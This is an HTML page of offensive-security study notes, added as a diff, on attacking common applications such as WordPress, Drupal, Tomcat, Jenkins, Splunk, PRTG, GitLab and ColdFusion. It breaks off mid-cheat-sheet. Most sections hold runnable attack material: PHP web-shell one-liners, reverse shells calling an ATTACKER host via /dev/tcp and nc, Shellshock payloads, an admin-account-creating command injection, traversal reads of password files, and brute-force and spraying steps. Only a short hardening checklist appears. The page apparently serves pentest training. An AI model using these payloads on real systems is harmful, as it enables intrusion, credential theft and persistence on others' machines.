@@ -1,0 +1,314 @@
+<!DOCTYPE html><html><head><meta charset='UTF-8'><meta name='viewport' content='width=device-width,initial-scale=1'><title>Attacking Common Applications</title><style>
+:root{--bg:#0a0e14;--panel:#111722;--panel2:#141b26;--border:#22303f;--green:#9fef00;--green-dim:#5c7a17;--white:#e6edf3;--grey:#8b95a1;--red:#ff5c5c;--orange:#ffb454;--blue:#58a6ff;}
+*{box-sizing:border-box;}body{background:var(--bg);color:var(--white);margin:0;padding:0;font-family:'Segoe UI',Arial,sans-serif;line-height:1.65;}
+.page{max-width:960px;margin:0 auto;padding:40px 28px 80px;}
+h1,h2,h3{font-family:'Consolas','Menlo',monospace;color:var(--white);}
+code{font-family:'Consolas','Menlo',monospace;background:#1a2230;color:var(--green);padding:1px 5px;border-radius:3px;font-size:.91em;}
+.cover{text-align:center;padding:80px 20px 50px;border-bottom:2px solid var(--green);margin-bottom:10px;}
+.cover-badge{display:inline-block;color:var(--bg);background:var(--green);font-family:'Consolas',monospace;font-weight:bold;padding:6px 16px;border-radius:3px;letter-spacing:2px;font-size:13px;}
+.cover-title{font-size:32px;margin:22px 0 12px;}.cover-sub{color:var(--grey);font-size:15px;margin-bottom:30px;}
+.cover-meta div{border-left:3px solid var(--green-dim);padding:5px 13px;font-size:13.5px;max-width:620px;margin:10px auto;}
+.toc{padding:28px 0 8px;}.toc h2{color:var(--green);font-size:13px;letter-spacing:3px;text-transform:uppercase;border-bottom:1px solid var(--border);padding-bottom:9px;}
+.toc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:13px;}
+.toc-item{display:flex;align-items:center;gap:10px;background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:10px 13px;text-decoration:none;color:var(--white);font-size:13.5px;}
+.toc-num{color:var(--green);font-family:'Consolas',monospace;font-weight:bold;font-size:12px;}
+.module{padding:36px 0;border-top:1px solid var(--border);}
+.module h2{font-size:20px;display:flex;align-items:center;gap:12px;margin-bottom:14px;}
+.tag{background:var(--green);color:var(--bg);font-size:12px;padding:3px 9px;border-radius:4px;font-weight:bold;}
+.module h3{color:var(--green);font-size:15px;margin-top:22px;border-left:3px solid var(--green);padding-left:9px;}
+p{color:#c8d1dc;font-size:15px;}
+pre.code{background:#0d1117;border:1px solid var(--border);border-left:3px solid var(--green);border-radius:6px;padding:11px 14px;overflow-x:auto;white-space:pre-wrap;word-wrap:break-word;margin:9px 0;}
+pre.code code{background:none;padding:0;color:var(--white);font-size:13px;}
+pre.code .usr{color:var(--green);} pre.code .path{color:var(--blue);} pre.code .dollar{color:var(--grey);}
+.code-label{color:var(--blue);font-size:10px;letter-spacing:1px;text-transform:uppercase;margin:11px 0 -4px 0;font-family:'Consolas',monospace;}
+pre.output{background:#0a0e14;border:1px solid var(--border);border-radius:6px;padding:11px 14px;white-space:pre-wrap;word-wrap:break-word;margin:5px 0 12px;color:#9fb0c3;font-size:12.5px;}
+.opts{width:100%;border-collapse:collapse;margin:9px 0 15px;font-size:13px;}
+.opts th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.opts td{padding:8px 9px;border-bottom:1px solid #1a2230;color:#c8d1dc;vertical-align:top;}
+.opts td.flag{font-family:'Consolas',monospace;color:var(--green);white-space:nowrap;font-weight:bold;}
+.cheat{width:100%;border-collapse:collapse;margin:12px 0;font-size:12px;}
+.cheat th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.cheat td{padding:6px 9px;border-bottom:1px solid #1a2230;vertical-align:top;}
+.callout{display:flex;gap:10px;background:var(--panel2);border-radius:6px;padding:10px 14px;margin:12px 0;font-size:13.5px;color:#c8d1dc;border-left:3px solid var(--grey);}
+.callout.tip{border-left-color:var(--green);} .callout.warn{border-left-color:var(--orange);} .callout.note{border-left-color:var(--blue);}
+.diagram{margin:14px 0;border-radius:10px;overflow:hidden;box-shadow:0 0 0 1px var(--border);}
+.diagram svg{display:block;width:100%;height:auto;}
+footer{text-align:center;padding:28px 20px;color:var(--grey);font-size:12px;border-top:1px solid var(--border);font-family:'Consolas',monospace;}
+@media print{body{background:#0a0e14!important;-webkit-print-color-adjust:exact;print-color-adjust:exact;}}
+@media (max-width:700px){.toc-grid{grid-template-columns:1fr;}}
+</style>
+<body><div class='page'><section class="cover">
+<div class="cover-badge">WEB &middot; INFRASTRUCTURE</div>
+<h1 class="cover-title">ATTACKING COMMON APPLICATIONS</h1>
+<p class="cover-sub">CMS &middot; CI/CD &middot; SIEM &middot; Network Monitoring &middot; Thick Clients &middot; Directory Services</p>
+<div class="cover-meta">
+<div><span>Focus</span>Enumerating and exploiting the applications pentesters repeatedly meet on internal and external assessments</div>
+</div></section><section class="toc"><h2>Contents</h2><div class="toc-grid">
+<a class="toc-item" href="#s01"><span class="toc-num">01</span><span>Discovery &amp; Enumeration</span></a>
+<a class="toc-item" href="#s02"><span class="toc-num">02</span><span>WordPress</span></a>
+<a class="toc-item" href="#s03"><span class="toc-num">03</span><span>Joomla</span></a>
+<a class="toc-item" href="#s04"><span class="toc-num">04</span><span>Drupal</span></a>
+<a class="toc-item" href="#s05"><span class="toc-num">05</span><span>Tomcat</span></a>
+<a class="toc-item" href="#s06"><span class="toc-num">06</span><span>Jenkins</span></a>
+<a class="toc-item" href="#s07"><span class="toc-num">07</span><span>Splunk</span></a>
+<a class="toc-item" href="#s08"><span class="toc-num">08</span><span>PRTG Network Monitor</span></a>
+<a class="toc-item" href="#s09"><span class="toc-num">09</span><span>osTicket</span></a>
+<a class="toc-item" href="#s10"><span class="toc-num">10</span><span>GitLab</span></a>
+<a class="toc-item" href="#s11"><span class="toc-num">11</span><span>CGI &amp; Shellshock</span></a>
+<a class="toc-item" href="#s12"><span class="toc-num">12</span><span>Thick Client Applications</span></a>
+<a class="toc-item" href="#s13"><span class="toc-num">13</span><span>ColdFusion</span></a>
+<a class="toc-item" href="#s14"><span class="toc-num">14</span><span>IIS Tilde Enumeration</span></a>
+<a class="toc-item" href="#s15"><span class="toc-num">15</span><span>LDAP &amp; LDAP Injection</span></a>
+<a class="toc-item" href="#s16"><span class="toc-num">16</span><span>Mass Assignment</span></a>
+<a class="toc-item" href="#s17"><span class="toc-num">17</span><span>Apps Connecting to Services</span></a>
+<a class="toc-item" href="#s18"><span class="toc-num">18</span><span>Other Apps &amp; Hardening</span></a>
+<a class="toc-item" href="#s19"><span class="toc-num">19</span><span>Cheat Sheet</span></a>
+</div></section><section class="module" id="s01"><h2><span class="tag">01</span> Discovery &amp; Enumeration</h2>
+<p>An organization's asset inventory is often incomplete. Our enumeration (forgotten apps, trial licenses converted to unauthenticated "free" tiers, default creds) directly strengthens the client's own inventory.</p>
+<div class="code-label">Targeted Nmap web discovery across a large scope</div>
+<pre class="code"><code>nmap -p 80,443,8000,8080,8180,8888,10000 --open -oA web_discovery -iL scope_list</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Feed the Nmap XML into <b>EyeWitness</b> or <b>Aquatone</b> to screenshot every web host at once and triage hundreds of targets visually instead of browsing each one.</div></div>
+<p>Keep a dedicated Application Discovery section in your notes (scope, scans, screenshots, interesting hosts) -- time/date-stamp every scan and save the exact syntax used.</p>
+</section><section class="module" id="s02"><h2><span class="tag">02</span> WordPress</h2>
+<p>~32% of the internet. 89% of its CVEs are in plugins, not core -- enumerate plugins and themes thoroughly.</p>
+<div class="code-label">Fingerprint via source and plugin/theme directories</div>
+<pre class="code"><code>curl -s http://blog.target.local | grep WordPress
+curl -s http://blog.target.local/ | grep -E "themes|plugins"</code></pre>
+<div class="code-label">wp-login.php leaks valid usernames (different error for bad user vs bad password)</div>
+<pre class="output">"The password for username admin is incorrect."   -> valid user
+"The username someone is not registered on this site."  -> invalid user</pre>
+<div class="code-label">WPScan -- full enumeration + vuln DB</div>
+<pre class="code"><code>sudo wpscan --url http://blog.target.local --enumerate --api-token &lt;token&gt;</code></pre>
+<div class="code-label">XML-RPC brute force (faster than wp-login)</div>
+<pre class="code"><code>sudo wpscan --password-attack xmlrpc -t 20 -U john -P rockyou.txt --url http://blog.target.local</code></pre>
+<div class="code-label">Theme editor RCE (admin access required)</div>
+<pre class="code"><code>system($_GET['dcfdd5e021a869fcc6dfaef8bf31377e']);
+curl http://blog.target.local/wp-content/themes/twentynineteen/404.php?0=id</code></pre>
+<p>Metasploit's <code>exploit/unix/webapp/wp_admin_shell_upload</code> automates admin-creds-to-shell (needs <code>VHOST</code> set for vhost-based labs).</p>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>mail-masta &le;1.0 -- unauthenticated LFI via the <code>pl</code> parameter: <code>curl .../mail-masta/inc/campaign/count_of_send.php?pl=/etc/passwd</code>. wpDiscuz 7.0.4 -- unauthenticated RCE via file-upload MIME bypass (CVE-2020-24186).</div></div>
+</section><section class="module" id="s03"><h2><span class="tag">03</span> Joomla</h2>
+<div class="code-label">Fingerprint via source, README.txt, or manifest XML</div>
+<pre class="code"><code>curl -s http://dev.target.local/ | grep Joomla
+curl -s http://dev.target.local/administrator/manifests/files/joomla.xml | xmllint --format -</code></pre>
+<div class="code-label">droopescan -- version, extensions, login page</div>
+<pre class="code"><code>sudo pip3 install droopescan
+droopescan scan joomla --url http://dev.target.local/</code></pre>
+<p>Default admin login portal: <code>/administrator/index.php</code>. User enumeration returns only a generic error, so brute-force is the main lever (<code>joomla-brute.py</code>) -- weak installs still use <code>admin:admin</code>.</p>
+<div class="code-label">Template editor RCE (admin access required)</div>
+<pre class="code"><code>system($_GET['dcfdd5e021a869fcc6dfaef8bf31377e']);
+curl http://dev.target.local/templates/protostar/error.php?dcfdd5e021a869fcc6dfaef8bf31377e=id</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>CVE-2019-10945 (Joomla 1.5.0-3.9.4): authenticated directory traversal + arbitrary file deletion -- useful to read/delete files even without RCE if the admin panel is internal-only.</div></div>
+</section><section class="module" id="s04"><h2><span class="tag">04</span> Drupal</h2>
+<div class="code-label">Fingerprint via meta generator, footer, or node URIs</div>
+<pre class="code"><code>curl -s http://drupal.target.local | grep Drupal   # /node/&lt;id&gt; URIs are a Drupal tell
+droopescan scan drupal -u http://drupal.target.local</code></pre>
+<h3>PHP Filter Module RCE (admin access required)</h3>
+<p>Drupal &lt;8: enable the built-in <b>PHP filter</b> module, create a Basic page, set Text format to "PHP code":</p>
+<pre class="code"><code>&lt;?php system($_GET['dcfdd5e021a869fcc6dfaef8bf31377e']); ?&gt;</code></pre>
+<p>Drupal 8+: the module isn't bundled -- download and install it manually, then repeat (get client sign-off first).</p>
+<h3>Backdoored Module Upload</h3>
+<p>Add a web shell + <code>.htaccess</code> (Drupal blocks direct /modules access) into a legit module like CAPTCHA, re-archive, install via Extend, then hit <code>/modules/captcha/shell.php?...=id</code>.</p>
+<h3>The Drupalgeddon Trio</h3>
+<table class='opts'><thead><tr><th>CVE</th><th>Name / Effect</th></tr></thead><tbody>
+<tr><td class='flag'>CVE-2014-3704</td><td>Drupalgeddon -- pre-auth SQLi, used to create an admin user</td></tr>
+<tr><td class='flag'>CVE-2018-7600</td><td>Drupalgeddon2 -- unauth RCE (bad input sanitization at registration)</td></tr>
+<tr><td class='flag'>CVE-2018-7602</td><td>Drupalgeddon3 -- authenticated RCE via Form API, needs node-delete rights</td></tr>
+</tbody></table>
+<pre class="code"><code>python2.7 drupalgeddon.py -t http://drupal.target.local -u hacker -p pwnd
+python3 drupalgeddon2.py   # interactive, uploads a PHP webshell</code></pre>
+</section><section class="module" id="s05"><h2><span class="tag">05</span> Tomcat</h2>
+<div class="code-label">Fingerprint via Server header, an invalid page, or /docs</div>
+<pre class="code"><code>curl -s http://app.target.local:8080/docs/ | grep Tomcat</code></pre>
+<p>Key files: <code>conf/tomcat-users.xml</code> (creds + roles: <code>manager-gui</code>, <code>manager-script</code>, <code>manager-jmx</code>, <code>manager-status</code>), <code>WEB-INF/web.xml</code> (routes -&gt; classes, useful via LFI).</p>
+<div class="code-label">Brute-force the manager login (Metasploit)</div>
+<pre class="code"><code>use auxiliary/scanner/http/tomcat_mgr_login
+set RHOSTS &lt;ip&gt;; set RPORT 8180; set VHOST web01.target.local; set stop_on_success true</code></pre>
+<div class="code-label">WAR upload -&gt; RCE once logged into /manager/html</div>
+<pre class="code"><code>zip -r backup.war cmd.jsp
+# or, in one shot:
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=&lt;ip&gt; LPORT=4443 -f war &gt; backup.war</code></pre>
+<p>Deploy -&gt; browse to <code>/backup/cmd.jsp?cmd=id</code>. <b>Undeploy</b> to clean up, and still log the artifact for the report.</p>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Ghostcat (CVE-2020-1938): unauthenticated LFI via the AJP connector (port 8009) on Tomcat &lt;9.0.31/8.5.51/7.0.100 -- <code>tomcat-ajp.lfi.py host -p 8009 -f WEB-INF/web.xml</code>, reads are confined to the webapps folder.</div></div>
+</section><section class="module" id="s06"><h2><span class="tag">06</span> Jenkins</h2>
+<p>Runs on Tomcat, port 8080 by default; often installed as SYSTEM/root -- a strong AD foothold if internal.</p>
+<div class="code-label">Script Console RCE (http://host:8000/script) -- runs arbitrary Groovy</div>
+<pre class="code"><code>def cmd = 'id'
+def sout = new StringBuffer(), serr = new StringBuffer()
+def proc = cmd.execute()
+proc.consumeProcessOutput(sout, serr)
+proc.waitForOrKill(1000)
+println sout</code></pre>
+<div class="code-label">Groovy reverse shell (Linux)</div>
+<pre class="code"><code>r = Runtime.getRuntime()
+p = r.exec(["/bin/bash","-c","exec 5&lt;&gt;/dev/tcp/ATTACKER/8443;cat &lt;&amp;5 | while read line; do \$line 2&gt;&amp;5 &gt;&amp;5; done"] as String[])
+p.waitFor()</code></pre>
+<p>On Windows, use a PowerShell download cradle or the Groovy Java-socket reverse shell snippet.</p>
+<div class="callout note"><span class="callout-icon">&#8505;</span><div>CVE-2018-1999002 + CVE-2019-1003000 chain: pre-auth RCE bypassing the Groovy sandbox on 2.137. CVE affecting 2.150.2 lets JOB-create + BUILD users (often anonymous by default) run code.</div></div>
+</section><section class="module" id="s07"><h2><span class="tag">07</span> Splunk</h2>
+<p>Web UI on 8000, REST/management API on 8089. Trial converts to an unauthenticated free tier after 60 days -- a classic forgotten-instance foothold. Default creds (older versions): <code>admin:changeme</code>.</p>
+<div class="code-label">RCE via a custom Splunk application (scripted input)</div>
+<pre class="code"><code>splunk_shell/
++-- bin/      (rev.py, run.bat, run.ps1)
++-- default/  (inputs.conf)</code></pre>
+<pre class="code"><code># inputs.conf
+[script://./bin/rev.py]
+disabled = 0
+interval = 10
+sourcetype = shell</code></pre>
+<p>Package as a tarball/.spl and use <b>Install app from file</b>. The script fires automatically on upload/enable -- start your listener first.</p>
+<pre class="code"><code>tar -cvzf updater.tar.gz splunk_shell/</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Splunk ships Python by default on both Windows and Linux, so a Python reverse shell always works regardless of OS; use PowerShell/.bat for Windows-specific delivery. On a deployment server, dropping the app into <code>$SPLUNK_HOME/etc/deployment-apps</code> pushes it to every Universal Forwarder.</div></div>
+</section><section class="module" id="s08"><h2><span class="tag">08</span> PRTG Network Monitor</h2>
+<p>Agentless monitor, web UI typically on 80/443/8080. Default creds <code>prtgadmin:prtgadmin</code> are often pre-filled and unchanged.</p>
+<div class="code-label">CVE-2018-9276 -- authenticated command injection via Notifications</div>
+<p>Setup &gt; Account Settings &gt; Notifications &gt; Add new notification &gt; tick <b>EXECUTE PROGRAM</b> &gt; pick any demo .ps1 &gt; put the command in the <b>Parameter</b> field:</p>
+<pre class="code"><code>test.txt;net user prtgadm1 Pwn3d_by_PRTG! /add;net localgroup administrators prtgadm1 /add</code></pre>
+<p>Click <b>Test</b> to fire it (blind -- no output). Confirm with CrackMapExec:</p>
+<pre class="code"><code>sudo crackmapexec smb &lt;ip&gt; -u prtgadm1 -p 'Pwn3d_by_PRTG!'</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>A scheduled notification doubles as a persistence mechanism on a long engagement.</div></div>
+</section><section class="module" id="s09"><h2><span class="tag">09</span> osTicket</h2>
+<p>osTicket itself rarely has exploitable CVEs (CVE-2020-24881 is an SSRF exception) -- its real value is as a pivot for OSINT and social engineering.</p>
+<div class="code-label">Turn a support ticket into a valid company email</div>
+<p>Submit a ticket -&gt; get assigned e.g. <code>940288@target.local</code> -&gt; use that address to self-register on an exposed Slack/GitLab/wiki that requires a company email, then read the confirmation inside the ticket.</p>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Real-world pattern: agents resetting a user's VPN password to a standard "new joiner" value and sending it in plaintext over the ticket -- try that standard password against other exposed portals (VPN, webmail) and spray it across a company user list built with <code>linkedin2username</code>.</div></div>
+<p>Also export the built-in address book -- more emails/usernames for password spraying.</p>
+</section><section class="module" id="s10"><h2><span class="tag">10</span> GitLab</h2>
+<p>Version is only visible via <code>/help</code> when logged in. Check <code>/explore</code> for public projects (hardcoded creds, API keys, SSH keys) even unauthenticated.</p>
+<div class="code-label">Username enumeration via self sign-up (works even if sign-up is disabled)</div>
+<pre class="code"><code>./gitlab_userenum.sh --url http://gitlab.target.local:8081/ --userlist users.txt
+# "Email has already been taken" on /users/sign_up also confirms valid emails</code></pre>
+<div class="code-label">Authenticated RCE -- GitLab CE &le;13.10.2 (ExifTool metadata handling)</div>
+<pre class="code"><code>python3 gitlab_13_10_2_rce.py -t http://gitlab.target.local:8081 -u mrb3n -p password1 \
+  -c 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2&gt;&amp;1|nc ATTACKER 8443 &gt;/tmp/f'</code></pre>
+<div class="callout note"><span class="callout-icon">&#8505;</span><div>Default lockout: 10 failed logins / 10-minute unlock (configurable from 16.6+ via <code>max_login_attempts</code> / <code>failed_login_attempts_unlock_period_in_minutes</code>) -- pace brute-force/spray attempts accordingly.</div></div>
+</section><section class="module" id="s11"><h2><span class="tag">11</span> CGI &amp; Shellshock</h2>
+<h3>Tomcat CGI -- CVE-2019-0232</h3>
+<p>Windows Tomcat with <code>enableCmdLineArguments</code> on (9.0.0.M1-9.0.17, 8.5.0-8.5.39, 7.0.0-7.0.93) fails to validate the query string passed as CGI args.</p>
+<pre class="code"><code>ffuf -w /usr/share/dirb/wordlists/common.txt -u http://TARGET:8080/cgi/FUZZ.bat
+http://TARGET:8080/cgi/welcome.bat?&amp;dir
+# patched filter bypassed by URL-encoding:
+http://TARGET:8080/cgi/welcome.bat?&amp;c%3A%5Cwindows%5Csystem32%5Cwhoami.exe</code></pre>
+<h3>Shellshock -- CVE-2014-6271</h3>
+<p>Bash &lt;4.3 executes trailing commands appended after a function definition stored in an environment variable (e.g. the User-Agent header reaching a CGI script).</p>
+<pre class="code"><code>curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/passwd' http://TARGET/cgi-bin/access.cgi
+curl -H 'User-Agent: () { :; }; /bin/bash -i >&amp; /dev/tcp/ATTACKER/7777 0>&amp;1' http://TARGET/cgi-bin/access.cgi</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Find CGI scripts first: <code>gobuster dir -u http://TARGET/cgi-bin/ -w small.txt -x cgi</code>. Still shows up on IoT/embedded devices today.</div></div>
+</section><section class="module" id="s12"><h2><span class="tag">12</span> Thick Client Applications</h2>
+<p>Locally-installed apps (Java/.NET/C++). Two-tier = talks straight to the DB (worse); three-tier = talks to an app server first (better, but still gets web-style bugs: SQLi, path traversal).</p>
+<table class='opts'><thead><tr><th>Phase</th><th>Tools</th></tr></thead><tbody>
+<tr><td class='flag'>Static / info gathering</td><td>CFF Explorer, Detect It Easy, Strings, ProcMon</td></tr>
+<tr><td class='flag'>Reversing / dynamic</td><td>Ghidra, IDA, x64dbg, dnSpy (.NET), JD-GUI/JADX (Java), Frida</td></tr>
+<tr><td class='flag'>Network</td><td>Wireshark, tcpdump, TCPView, Burp Suite</td></tr>
+</tbody></table>
+<h3>Recovering hardcoded credentials (dropped-file + memory dump)</h3>
+<p>Watch a launcher .exe with <b>ProcMon</b>; if it drops and deletes a temp file, lock down the Temp folder's ACL (deny Delete) to catch the artifact before cleanup. Decode/base64-reassemble the dropped script to get the real payload, then analyze it in <b>x64dbg</b> (break only on Exit, inspect the memory map for an <code>MZ</code>-signed region, dump it) and decompile with <b>de4dot</b> + <b>dnSpy</b> to read the plaintext hardcoded creds in source.</p>
+<h3>SQL Injection &amp; Path Traversal in a 3-tier client (JAR example)</h3>
+<ul>
+<li>Extract the client JAR; grep config (<code>beans.xml</code>, Spring) for server host/port and secrets.</li>
+<li>A signed JAR validates file hashes in <code>META-INF/MANIFEST.MF</code> -- strip the digests and the <code>.RSA</code>/<code>.SF</code> files, then re-sign-free rebuild with <code>jar -cmf MANIFEST.MF app.jar *</code> to patch and still run it.</li>
+<li>Path traversal: server strips <code>/</code> from input -- decompile with <b>JD-GUI</b>, patch the Java source that sets the folder argument to <code>".."</code>, recompile the single class, swap it back into the JAR.</li>
+<li>SQLi: client hashes the password client-side (<code>sha256(user+pass+secret)</code>) before sending, but the <b>username</b> is concatenated unsanitized into the SQL query server-side -- classic UNION injection still works to log in as an arbitrary role once you patch the client to send the raw password instead of the hash: <code>abc' UNION SELECT 1,'abc','a@b.com','abc','admin</code>.</li>
+</ul>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Web-specific bugs (XSS, CSRF, clickjacking) don't apply to thick clients, but SQLi, path traversal, DLL hijacking, buffer overflow, insecure storage and improper error handling all do.</div></div>
+</section><section class="module" id="s13"><h2><span class="tag">13</span> ColdFusion</h2>
+<p>Java-based (Adobe). Default ports: 80/443 (web), 8500 (SSL), 1935 (RPC), 5500 (server monitor). Tells: <code>.cfm</code>/<code>.cfc</code> files, <code>Server: ColdFusion</code> header, <code>/CFIDE/administrator/</code>.</p>
+<div class="code-label">searchsploit for the fingerprinted version</div>
+<pre class="code"><code>searchsploit adobe coldfusion</code></pre>
+<div class="code-label">CVE-2010-2861 -- directory traversal via the locale parameter</div>
+<pre class="code"><code>http://TARGET:8500/CFIDE/administrator/settings/mappings.cfm?locale=../../../../../../../ColdFusion8/lib/password.properties
+python2 14641.py &lt;target&gt; 8500 "../../../../../../../../ColdFusion8/lib/password.properties"</code></pre>
+<div class="code-label">CVE-2009-2265 -- unauthenticated file upload RCE (FCKeditor)</div>
+<pre class="code"><code>/CFIDE/scripts/ajax/FCKeditor/editor/filemanager/connectors/cfm/upload.cfm?Command=FileUpload&amp;Type=File
+python3 50057.py   # uploads a JSP payload and shells out</code></pre>
+</section><section class="module" id="s14"><h2><span class="tag">14</span> IIS Tilde Enumeration</h2>
+<p>Legacy IIS exposes 8.3 short filenames via the <code>~</code> character, letting you brute-force hidden file/folder names one character at a time (e.g. <code>~s</code> -&gt; <code>~se</code> -&gt; <code>~sec</code> -&gt; <code>secret~1</code>).</p>
+<div class="code-label">Automated scan</div>
+<pre class="code"><code>java -jar iis_shortname_scanner.jar 0 5 http://TARGET/</code></pre>
+<div class="code-label">Build a targeted wordlist from a discovered short prefix, then brute the full name/extension</div>
+<pre class="code"><code>egrep -r ^transf /usr/share/wordlists/* | sed 's/^[^:]*://' &gt; /tmp/list.txt
+gobuster dir -u http://TARGET/ -w /tmp/list.txt -x .aspx,.asp</code></pre>
+</section><section class="module" id="s15"><h2><span class="tag">15</span> LDAP &amp; LDAP Injection</h2>
+<p>LDAP (389/636) is a protocol, not a directory service itself -- Active Directory is one implementation of it. No encryption by default (need LDAPS/StartTLS).</p>
+<div class="code-label">ldapsearch -- query a directory</div>
+<pre class="code"><code>ldapsearch -H ldap://ldap.target.local:389 -D "cn=admin,dc=target,dc=local" -w secret123 \
+  -b "ou=people,dc=target,dc=local" "(mail=john.doe@target.local)"</code></pre>
+<h3>LDAP Injection</h3>
+<p>Same idea as SQLi, with LDAP metacharacters: <code>*</code> (wildcard), <code>(</code>/<code>)</code> (grouping), <code>|</code> (OR), <code>&amp;</code> (AND).</p>
+<pre class="code"><code># Query: (&(objectClass=user)(sAMAccountName=$username)(userPassword=$password))
+username = *          # matches any account for the given password
+password = *          # matches the given username with any password</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>A bare <code>*</code> in either login field is the fastest practical auth-bypass test against an LDAP-backed login form.</div></div>
+</section><section class="module" id="s16"><h2><span class="tag">16</span> Mass Assignment</h2>
+<p>Frameworks that auto-bind all submitted form fields to a model/object (classic in Ruby on Rails) let an attacker set fields the UI never exposed, if the backend has no whitelist.</p>
+<pre class="code"><code>{ "user": { "username": "hacker", "email": "hacker@example.com", "admin": true } }</code></pre>
+<div class="code-label">Real example: bypass a pending-admin-approval registration gate</div>
+<pre class="code"><code># Server code checks request.form['confirmed'] and trusts it blindly
+POST /register   username=new&amp;password=test&amp;confirmed=test</code></pre>
+<p>Prevention (Rails strong parameters pattern):</p>
+<pre class="code"><code>def user_params
+  params.require(:user).permit(:username, :email)
+end</code></pre>
+</section><section class="module" id="s17"><h2><span class="tag">17</span> Apps Connecting to Services</h2>
+<p>Local binaries that check connectivity to a DB/API often embed the connection string -- recoverable via static strings, disassembly, or a .NET/Java decompiler.</p>
+<div class="code-label">ELF -- break on the connect call and read the register</div>
+<pre class="code"><code>gdb ./octopus_checker
+gdb-peda$ set disassembly-flavor intel
+gdb-peda$ disas main            # locate call to SQLDriverConnect
+gdb-peda$ b *&lt;address of call&gt;
+gdb-peda$ run                   # RDX now holds the connection string in cleartext</code></pre>
+<div class="code-label">.NET DLL -- just decompile it</div>
+<pre class="code"><code>Get-FileMetaData .\MultimasterAPI.dll     # confirms .NET assembly
+# open in dnSpy -> read the Controller class -> plaintext SQL connection string</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Any recovered credential is worth testing for reuse against other exposed services (DB, VPN, other apps), not just the one it was found in.</div></div>
+</section><section class="module" id="s18"><h2><span class="tag">18</span> Other Notable Apps &amp; Hardening</h2>
+<table class='opts'><thead><tr><th>App</th><th>Abuse angle</th></tr></thead><tbody>
+<tr><td class='flag'>Axis2</td><td>Often sits atop Tomcat; weak/default creds -&gt; upload a webshell as an .AAR service file</td></tr>
+<tr><td class='flag'>WebSphere</td><td>Default <code>system:manager</code> -&gt; deploy a WAR like Tomcat</td></tr>
+<tr><td class='flag'>Zabbix / Nagios</td><td>SQLi, auth bypass, RCE via the monitoring API; check default creds (<code>nagiosadmin:PASSW0RD</code>)</td></tr>
+<tr><td class='flag'>WebLogic</td><td>190+ CVEs, many unauth Java-deserialization RCEs</td></tr>
+<tr><td class='flag'>vCenter</td><td>Weak creds, Struts2 RCE, unauth OVA upload (CVE-2021-22005); easy win if found running as SYSTEM/domain admin</td></tr>
+<tr><td class='flag'>Wikis / SharePoint</td><td>Internal search functionality has repeatedly surfaced valid credentials</td></tr>
+</tbody></table>
+<h3>Hardening Checklist</h3>
+<table class='opts'><thead><tr><th>Control</th><th>Detail</th></tr></thead><tbody>
+<tr><td class='flag'>Accurate asset inventory</td><td>Nmap + EyeWitness on a schedule; catch shadow IT and forgotten trial installs</td></tr>
+<tr><td class='flag'>Secure authentication</td><td>Strong passwords, disable/rename default admin accounts, enforce 2FA for admins</td></tr>
+<tr><td class='flag'>Access controls</td><td>Admin/login pages off the external network unless there's a real business need</td></tr>
+<tr><td class='flag'>Disable unsafe features</td><td>e.g. the WordPress PHP theme/plugin editor</td></tr>
+<tr><td class='flag'>Patch cadence + backups</td><td>Apply vendor patches promptly; keep restorable backups</td></tr>
+<tr><td class='flag'>Monitoring / WAF</td><td>Detect brute-force and anomalous admin activity</td></tr>
+</tbody></table>
+</section><section class="module" id="s19"><h2><span class="tag">19</span> Cheat Sheet</h2>
+<table class='cheat'><thead><tr><th>App / Topic</th><th>Quick hit</th></tr></thead><tbody>
+<tr><td>Web discovery at scale</td><td><code>nmap -p 80,443,8000,8080,8180,8888,10000 --open -iL scope_list</code> -&gt; EyeWitness/Aquatone</td></tr>
+<tr><td>WordPress enum</td><td><code>wpscan --url URL --enumerate --api-token TOKEN</code></td></tr>
+<tr><td>WordPress login brute</td><td><code>wpscan --password-attack xmlrpc -U user -P rockyou.txt --url URL</code></td></tr>
+<tr><td>WordPress RCE</td><td>Theme/plugin editor -&gt; <code>system($_GET[...]);</code> in an inactive theme's 404.php</td></tr>
+<tr><td>Joomla enum</td><td><code>droopescan scan joomla --url URL</code>; check <code>/administrator/manifests/files/joomla.xml</code></td></tr>
+<tr><td>Joomla RCE</td><td>Templates -&gt; Customise -&gt; edit error.php with a PHP one-liner</td></tr>
+<tr><td>Drupal enum</td><td><code>droopescan scan drupal -u URL</code>; CHANGELOG.txt for version</td></tr>
+<tr><td>Drupalgeddon2</td><td><code>python3 drupalgeddon2.py</code> (CVE-2018-7600, unauth RCE)</td></tr>
+<tr><td>Tomcat manager brute</td><td><code>auxiliary/scanner/http/tomcat_mgr_login</code></td></tr>
+<tr><td>Tomcat WAR RCE</td><td><code>msfvenom -p java/jsp_shell_reverse_tcp LHOST=.. LPORT=.. -f war &gt; x.war</code></td></tr>
+<tr><td>Ghostcat LFI</td><td><code>tomcat-ajp.lfi.py host -p 8009 -f WEB-INF/web.xml</code> (CVE-2020-1938)</td></tr>
+<tr><td>Jenkins RCE</td><td>Script Console (<code>/script</code>) -&gt; Groovy <code>cmd.execute()</code></td></tr>
+<tr><td>Splunk RCE</td><td>Custom app with a scripted input (<code>inputs.conf</code> + rev.py/.ps1) uploaded via "Install app from file"</td></tr>
